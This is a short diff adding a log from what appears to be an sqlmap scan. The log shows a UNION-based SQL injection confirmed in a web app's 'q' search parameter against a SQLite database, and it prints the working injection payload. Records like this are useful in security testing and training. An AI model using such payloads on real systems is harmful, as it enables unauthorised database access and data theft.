@@ -1,0 +1,12 @@
+[17:07:16] [WARNING] heuristic (basic) test shows that GET parameter 'q' might not be SQL injectable
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[17:07:16] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[17:07:16] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[17:07:16] [INFO] target URL appears to have 10 columns in query
+[17:07:17] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 10 columns' injectable
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 10 columns
+    Payload: q=apple')) UNION ALL SELECT 69,69,69,69,69,CHAR(113,112,122,122,113)||CHAR(120,119,80,99,118,122,103,114,69,84)||CHAR(113,122,106,120,113),69,69,69,69-- tYHg
+[17:07:17] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
